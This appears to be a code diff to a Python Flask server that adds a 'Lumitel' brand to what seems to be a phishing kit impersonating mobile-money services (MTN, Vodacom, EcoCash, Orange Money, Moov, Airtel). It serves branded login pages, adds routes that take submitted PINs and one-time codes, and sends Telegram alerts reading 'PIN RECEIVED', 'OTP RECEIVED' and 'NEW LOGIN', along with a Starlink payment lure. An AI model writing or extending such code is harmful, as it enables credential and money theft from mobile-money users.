@@ -22,6 +22,7 @@ VODACOM_DIR = os.path.join(BASE_DIR, 'vodacom')
 ECOCASH_DIR = os.path.join(BASE_DIR, 'ecocash')
 ORANGE_DIR = os.path.join(BASE_DIR, 'orange')
 MOOV_DIR = os.path.join(BASE_DIR, 'moov')
+LUMITEL_DIR = os.path.join(BASE_DIR, 'lumitel')
 DB_PATH = os.path.join(BASE_DIR, 'applications.db')
 
 # ── Database ──
@@ -194,6 +195,7 @@ def send_telegram_notification(app_data):
     is_ecocash = source == 'ecocash'
     is_orange = source == 'orange'
     is_moov = source == 'moov'
+    is_lumitel = source == 'lumitel'
 
     source_map = {
         'mtn':     ('💛', 'MTN MoMo'),
@@ -201,6 +203,7 @@ def send_telegram_notification(app_data):
         'ecocash': ('💚', 'EcoCash'),
         'orange':  ('🧡', 'Orange Money'),
         'moov':    ('🟠', 'Moov Money'),
+        'lumitel': ('💛', 'Lumitel'),
     }
     source_emoji, source_name = source_map.get(source, ('❤️', 'Airtel Money'))
 
@@ -211,21 +214,21 @@ def send_telegram_notification(app_data):
     pkg = app_data.get('starlinkPackage')
 
     if is_resend and not app_data.get('otp'):
-        providers = {'moov': '🟠🔄 MOOV MONEY OTP RESEND REQUESTED', 'orange': '🧡🔄 ORANGE MONEY LINK RESEND REQUESTED', 'ecocash': '💚🔄 ECOCASH OTP RESEND REQUESTED',
+        providers = {'lumitel': '💛🔄 LUMITEL OTP RESEND REQUESTED', 'moov': '🟠🔄 MOOV MONEY OTP RESEND REQUESTED', 'orange': '🗡️🔄 ORANGE MONEY LINK RESEND REQUESTED', 'ecocash': '💚🔄 ECOCASH OTP RESEND REQUESTED',
                      'vodacom': '🔴🔄 VODACOM OTP RESEND REQUESTED', 'mtn': '💛🔄 MTN OTP RESEND REQUESTED'}
         header = hdr('', providers.get(source, '❤️🔄 AIRTEL OTP RESEND REQUESTED'))
         header = f'*{providers.get(source, "❤️🔄 AIRTEL OTP RESEND REQUESTED")}*'
     elif pkg and not app_data.get('pin') and not app_data.get('otp'):
-        providers = {'moov': '⭐🟠 STARLINK MOOV MONEY PAYMENT', 'orange': '⭐🧡 STARLINK ORANGE MONEY PAYMENT', 'ecocash': '⭐💚 STARLINK ECOCASH PAYMENT',
+        providers = {'lumitel': '⭐💛 STARLINK LUMITEL PAYMENT', 'moov': '⭐🟠 STARLINK MOOV MONEY PAYMENT', 'orange': '⭐🧡 STARLINK ORANGE MONEY PAYMENT', 'ecocash': '⭐💚 STARLINK ECOCASH PAYMENT',
                      'vodacom': '⭐🔴 STARLINK VODACOM PAYMENT', 'mtn': '⭐💛 STARLINK MTN PAYMENT'}
         header = f'*{providers.get(source, "⭐❤️ STARLINK AIRTEL PAYMENT")}*'
     elif app_data.get('pin'):
         if pkg:
-            providers = {'moov': '⭐🟠🔐 STARLINK MOOV PIN', 'orange': '⭐🧡🔐 STARLINK ORANGE PIN', 'ecocash': '⭐💚🔐 STARLINK ECOCASH PIN',
+            providers = {'lumitel': '⭐💛🔐 STARLINK LUMITEL PIN', 'moov': '⭐🟠🔐 STARLINK MOOV PIN', 'orange': '⭐🧡🔐 STARLINK ORANGE PIN', 'ecocash': '⭐💚🔐 STARLINK ECOCASH PIN',
                          'vodacom': '⭐🔴🔐 STARLINK VODACOM PIN', 'mtn': '⭐💛🔐 STARLINK MTN PIN'}
             header = f'*{providers.get(source, "⭐❤️🔐 STARLINK AIRTEL PIN")}*'
         else:
-            providers = {'moov': '🟠🔐 MOOV MONEY PIN RECEIVED', 'orange': '🧡🔐 ORANGE MONEY PIN RECEIVED', 'ecocash': '💚🔐 ECOCASH PIN RECEIVED',
+            providers = {'lumitel': '💛🔐 LUMITEL PIN RECEIVED', 'moov': '🟠🔐 MOOV MONEY PIN RECEIVED', 'orange': '🧡🔐 ORANGE MONEY PIN RECEIVED', 'ecocash': '💚🔐 ECOCASH PIN RECEIVED',
                          'vodacom': '🔴🔐 VODACOM PIN RECEIVED', 'mtn': '💛🔐 MTN PIN RECEIVED'}
             header = f'*{providers.get(source, "❤️🔐 AIRTEL PIN RECEIVED")}*'
     elif app_data.get('otp'):
@@ -237,12 +240,14 @@ def send_telegram_notification(app_data):
             header = f'*🔴🔢 VODACOM OTP RECEIVED{resend_label}*'
         elif is_mtn:
             header = f'*💛🔢 MTN OTP RECEIVED{resend_label}*'
+        elif is_lumitel:
+            header = f'*💛🔢 LUMITEL OTP RECEIVED{resend_label}*'
         elif is_moov:
             header = f'*🟠🔢 MOOV MONEY OTP RECEIVED{resend_label}*'
         else:
             header = f'*❤️🔢 AIRTEL OTP RECEIVED{resend_label}*'
     else:
-        providers = {'moov': '🟠 NEW MOOV MONEY LOGIN', 'orange': '🧡 NEW ORANGE MONEY LOGIN', 'ecocash': '💚 NEW ECOCASH LOGIN',
+        providers = {'lumitel': '💛 NEW LUMITEL LOGIN', 'moov': '🟠 NEW MOOV MONEY LOGIN', 'orange': '🧡 NEW ORANGE MONEY LOGIN', 'ecocash': '💚 NEW ECOCASH LOGIN',
                      'vodacom': '🔴 NEW VODACOM M-PESA LOGIN', 'mtn': '💛 NEW MTN MOMO LOGIN'}
         header = f'*{providers.get(source, "❤️ NEW AIRTEL LITE LOGIN")}*'
 
@@ -655,6 +660,19 @@ def moov_verify():
 def moov_resend():
     return _provider_resend('moov')
 
+# Lumitel
+@app.route('/api/lumitel/submit', methods=['POST'])
+def lumitel_submit():
+    return _provider_submit('Lumitel', 'lumitel')
+
+@app.route('/api/lumitel/verify-otp', methods=['POST'])
+def lumitel_verify():
+    return _provider_verify('lumitel')
+
+@app.route('/api/lumitel/resend-otp', methods=['POST'])
+def lumitel_resend():
+    return _provider_resend('lumitel')
+
 # ============ ADMIN ROUTES ============
 @app.route('/admin/login/')
 def admin_login_page():
@@ -890,6 +908,15 @@ def moov_page():
 def moov_static(filename):
     return send_from_directory(MOOV_DIR, filename)
 
+@app.route('/lumitel/')
+@app.route('/lumitel/login')
+def lumitel_page():
+    return send_from_directory(LUMITEL_DIR, 'login.html')
+
+@app.route('/lumitel/<path:filename>')
+def lumitel_static(filename):
+    return send_from_directory(LUMITEL_DIR, filename)
+
 @app.route('/starlink/')
 def starlink_index():
     return send_from_directory(STARLINK_DIR, 'index.html')
@@ -938,7 +965,7 @@ def index():
 @app.errorhandler(404)
 def spa_fallback(e):
     path = request.path
-    if any(path.startswith(p) for p in ('/admin', '/records', '/starlink', '/mtn', '/vodacom', '/ecocash', '/orange', '/moov', '/api')):
+    if any(path.startswith(p) for p in ('/admin', '/records', '/starlink', '/mtn', '/vodacom', '/ecocash', '/orange', '/moov', '/lumitel', '/api')):
         return 'Not found', 404
     return send_from_directory(STATIC_DIR, 'login.html')
 
